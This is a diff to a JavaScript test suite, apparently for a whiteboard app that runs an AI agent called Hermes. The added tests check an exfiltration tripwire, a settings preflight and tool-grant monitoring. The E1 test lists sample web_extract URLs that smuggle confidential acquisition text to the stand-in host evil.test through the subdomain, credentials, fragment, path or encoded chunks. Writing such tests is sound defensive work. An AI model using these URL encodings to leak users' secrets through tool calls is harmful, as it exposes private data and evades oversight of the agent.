@@ -712,6 +712,11 @@ function gateway(options = {}) {
         return { session_id: `s${sessions}`, stored_session_id: `stored${sessions}` }
       }
 
+      if (method === 'config.get') {
+        if (options.progress instanceof Error) throw options.progress
+        return Object.hasOwn(options, 'progress') ? options.progress : { key: 'verbose', value: 'all', scope: 'session' }
+      }
+
       if (method === 'prompt.submit') {
         for (const payload of options.tools || []) {
           for (const listener of [...(listeners['tool.start'] || [])]) listener({ payload, session_id: params.session_id })
@@ -746,6 +751,76 @@ function gateway(options = {}) {
   host.requestProfile = async (_route, method, params) => host.request(method, params)
   return { calls, creates: () => calls.filter(([method]) => method === 'session.create').map(([, params]) => params), host }
 }
+
+test('E1 extraction tripwire consumes whole URLs, short chunks, and a per-run host cap', async () => {
+  const text = 'Acquisition target is Contoso Ltd offer price forty million CFO secret ALPHA 7731'
+  for (const url of [
+    'https://acquisition.target.is.contoso.evil.test/',
+    'https://acquisition:target-is-contoso@evil.test/',
+    'https://evil.test/#acquisition-target-is-contoso',
+    'https://evil.test/acquisition-target-is-contoso',
+    `https://evil.test/${'a1'.repeat(30)}`,
+    `https://evil.test/${Array(4).fill('Ab3dEf7hJk2mNp9qRs4t').join('.')}`
+  ]) {
+    const hermes = gateway({ tools: [{ name: 'web_extract', args: { urls: [url] } }] })
+    const wb = load({ host: hermes.host })
+    await assert.rejects(wb.runSession({ text, title: 'E1', maxMs: 1000, maxSteps: 20 }), /Stopped:/, url)
+    assert.ok(hermes.calls.some(([method]) => method === 'session.interrupt'))
+  }
+  const hermes = gateway({ tools: Array.from({ length: 9 }, (_, n) => ({ name: 'web_extract', args: { urls: [`https://source${n}.test/`] } })) })
+  const wb = load({ host: hermes.host })
+  await assert.rejects(wb.runSession({ text: 'Research suppliers', title: 'E1', maxMs: 1000, maxSteps: 20 }), /distinct hosts/)
+})
+
+test('E2 progress is verified through session config before any prompt, otherwise archived', async () => {
+  for (const progress of [undefined, {}, { key: 'verbose', value: 'off', scope: 'session' }, { key: 'verbose', value: 'mystery', scope: 'session' }, { key: 'verbose', value: 'all' }, new Error('unknown config key')]) {
+    const hermes = gateway({ progress })
+    const wb = load({ host: hermes.host })
+    await assert.rejects(wb.runSession({ text: 'Private board text', title: 'E2', maxMs: 1000 }), /progress|unknown config key/i)
+    assert.equal(hermes.calls.some(([method]) => method === 'prompt.submit'), false)
+    assert.ok(hermes.calls.some(([method]) => method === 'session.archive'))
+  }
+  for (const value of ['all', 'new', 'verbose']) {
+    const hermes = gateway({ progress: { key: 'verbose', value, scope: 'session' } })
+    const wb = load({ host: hermes.host })
+    await wb.runSession({ text: 'Research', title: 'E2', maxMs: 1000 })
+    const preflight = hermes.calls.findIndex(([method]) => method === 'config.get')
+    assert.ok(preflight >= 0 && preflight < hermes.calls.findIndex(([method]) => method === 'prompt.submit'))
+    assert.deepEqual(hermes.calls[preflight][1], { key: 'verbose', session_id: 's1' })
+    assert.equal(hermes.calls.some(([method]) => method === 'config.set'), false)
+  }
+})
+
+test('E3 every session.info tool snapshot is checked during the turn', async () => {
+  for (const tools of [{ web: ['web_search', 'terminal'] }, {}, { web: [] }, { web: 'web_search' }, null]) {
+    const hermes = turnGateway({ events: [['session.info', { tools }]], complete: { text: 'Unsafe success' } })
+    const wb = load({ host: hermes.host })
+    await assert.rejects(wb.runSession({ text: 'Research', title: 'E3', maxMs: 1000 }), /tool.*grant/i)
+    assert.ok(hermes.calls.includes('session.interrupt'))
+  }
+  const safe = turnGateway({ events: [['session.info', { model: 'changed' }], ['session.info', { tools: { web: ['web_extract'] } }]], complete: { text: 'Safe answer' } })
+  const wb = load({ host: safe.host })
+  assert.equal((await wb.runSession({ text: 'Research', title: 'E3', maxMs: 1000 })).reply, 'Safe answer')
+})
+
+test('E3 tools drifting while progress preflight awaits cannot reach prompt', async () => {
+  const hermes = gateway()
+  let info
+  const onEvent = hermes.host.onEvent
+  hermes.host.onEvent = (name, listener) => {
+    if (name === 'session.info') info = listener
+    return onEvent(name, listener)
+  }
+  const request = hermes.host.request
+  hermes.host.requestProfile = async (_route, method, params) => {
+    if (method === 'config.get') info({ session_id: 's1', payload: { tools: { web: ['web_search', 'terminal'] } } })
+    return request(method, params)
+  }
+  const wb = load({ host: hermes.host })
+  await assert.rejects(wb.runSession({ text: 'Research', title: 'E3 race', maxMs: 1000 }), /tool.*grant/i)
+  assert.equal(hermes.calls.some(([method]) => method === 'prompt.submit'), false)
+  assert.ok(hermes.calls.some(([method]) => method === 'session.archive'))
+})
 
 test('tier zero: every planning action uses a tool-less one-shot, never a session', async () => {
   for (const action of ['build', 'tidy', 'brief', 'ask', 'unpack']) {
@@ -876,6 +951,9 @@ test('provenance: hand and route refuse unconfirmed non-person text', async () =
     else await wb.runAgent(note.id)
     assert.equal(prompts.length, 1)
     assert.match(prompts[0], /kanban/)
+    assert.match(prompts[0], /best-effort tripwire, not prevention/i)
+    assert.match(prompts[0], /web_search.*leak/i)
+    assert.match(prompts[0], /fetch.*already.*in flight/i)
     assert.equal(hermes.creates().length, 0)
     assert.equal(hermes.calls.some(([method]) => method === 'prompt.submit'), false)
   }
@@ -1379,6 +1457,7 @@ test('Hand to Hermes, Ask and the model list all go to the selected profile', as
     if (args[1] === 'session.create') listeners['session.info']?.({ session_id: 's1', payload: { tools: { web: ['web_search'] } } })
 
     if (args[1] === 'tools.show') return { sections: [{ tools: [{ name: 'web_search' }] }], total: 1 }
+    if (args[1] === 'config.get') return { key: 'verbose', value: 'all', scope: 'session' }
     if (args[1] === 'prompt.submit') listeners['message.complete']({ payload: { text: 'Done' }, session_id: 's1' })
     return args[1] === 'model.options' ? { providers: [] } : { session_id: 's1', stored_session_id: 'stored1' }
   }
@@ -1399,7 +1478,7 @@ test('Hand to Hermes, Ask and the model list all go to the selected profile', as
   wb.hydrate(memoryStorage())
   await wb.runSession({ maxMs: 1000, maxSteps: 4, role: 'agent', text: 'do it', title: 'T' })
   await wb.loadModelOptions()
-  assert.deepEqual(hermes.calls.filter(call => call.via === 'requestProfile').map(call => `${call.method} ${typeof call.route === 'string' ? call.route : call.route.profile}`), ['session.create whiteboard-agent', 'tools.show whiteboard-agent', 'prompt.submit whiteboard-agent', 'model.options work'])
+  assert.deepEqual(hermes.calls.filter(call => call.via === 'requestProfile').map(call => `${call.method} ${typeof call.route === 'string' ? call.route : call.route.profile}`), ['session.create whiteboard-agent', 'tools.show whiteboard-agent', 'config.get whiteboard-agent', 'prompt.submit whiteboard-agent', 'model.options work'])
   // Session IDs do not route sockets: every request remains pinned to its owner.
   assert.equal(hermes.calls.some(call => call.via === 'request' && call.method === 'prompt.submit'), false)
   assert.equal(hermes.calls.some(call => call.via === 'request' && call.method === 'session.create'), false)
@@ -1476,6 +1555,7 @@ function turnGateway({ complete, events = [], history }) {
       }
 
       if (method === 'tools.show') return { sections: [{ tools: [{ name: 'web_search' }] }], total: 1 }
+      if (method === 'config.get') return { key: 'verbose', value: 'all', scope: 'session' }
 
       if (method === 'prompt.submit') {
         events.forEach(([name, payload]) => fire(name, payload))
